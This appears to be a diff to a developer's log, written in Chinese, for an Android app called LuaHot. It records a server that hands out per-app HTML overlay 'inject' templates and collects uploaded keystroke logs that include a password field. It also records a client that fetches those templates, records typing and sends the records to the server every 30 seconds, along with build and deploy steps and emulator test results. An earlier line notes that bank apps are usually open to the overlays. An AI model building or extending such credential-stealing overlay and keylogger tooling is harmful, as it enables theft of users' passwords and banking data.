@@ -192,3 +192,32 @@ Android 14 模拟器 5556 实测：
   `INJECT TEST / overlay for settings / OK`，截图全屏已变暗（像素 R8 G8 B6），点 OK → `inject ev hidden`。
 - 说明：系统设置 `com.android.settings` 的窗口带 `HIDE_NON_SYSTEM_OVERLAY_WINDOWS`，第三方悬浮窗会被系统隐藏，
   所以 settings 上不显示属正常；目标应用若是银行/普通 App 一般不受此限制（除非它也设了这个 flag）。
+
+## 阶段 1.8 · 服务端联动：注入模板下发 + 按键记录上传（commit 见 git log）
+
+### 服务端（D:\trans\tf-platform-api，commit 2dc650a；已部署到 15）
+
+新增 `internal/app/api/kez_ext_api.go`（文件存储，路径 `/app/data/kez-*`）：
+
+| 方法 | 路径 | 说明 |
+|---|---|---|
+| GET | `/api/inject/template?package=<pkg>` | 返回该包的 HTML 模板（text/html），无则 404 JSON |
+| GET | `/api/inject/list` | `{"ok":true,"packages":[...]}` |
+| POST | `/api/admin/inject/template`（X-Api-Token） | `{"package","html"}` 保存模板 |
+| POST | `/api/keylog/upload` | `{"device","entries":[{time,kind,pkg,key,text,password}]}` 追加到 `data/kez-keylog/<device>.jsonl` |
+| GET | `/api/keylog/list?device=&limit=` | 读取最近 N 条 |
+
+- 构建：`GOOS=linux GOARCH=amd64 CGO_ENABLED=0 go build -trimpath -ldflags "-w -s" -o tf-api-linux ./cmd/tf-api`（Windows 上 Go 1.24，模块缓存可用）。
+- 部署：备份容器内 `/app/tf-api` 到 `/tmp/tf-api-backup-*`，`docker cp` 新二进制，root chown/chmod，`docker restart yaarsa-api`，health 变 healthy。
+- 已实测：`/api/inject/list` 200；admin 保存 `com.android.launcher3` 模板后 `/api/inject/template` 返回 HTML；
+  keylog upload 写入并 `/api/keylog/list?device=emulator-5556` 读回。
+
+### 客户端（base 1.8.0，versionCode 12，`dist/LuaHot-1.8.0-base.apk`）
+
+- `inject.fetch(pkg[, url]) -> {ok,size[,error]}`：从 `/api/inject/template?package=<pkg>` 拉模板并注册。
+- `keylog.upload([device[, url]]) -> {ok,sent,uploaded}`：把尚未上传的内存记录批量 POST 到
+  `/api/keylog/upload`，成功后按时间戳去重；`server.keylogUpload(...)` 为同义别名。
+- `samples/keylog-upload.lua`：inject.fetch + keylog.start + 每 30 秒增量上传。
+- Android 14 模拟器 5556 实测：`inject.fetch ok=true size=263`；adb 输入后
+  `keylog.upload ok=true sent=1 uploaded=1`，再传 `sent=0`；服务端 list 返回
+  `{"kind":"text","pkg":"com.naot.luahot","text":"...abzzz"}`。
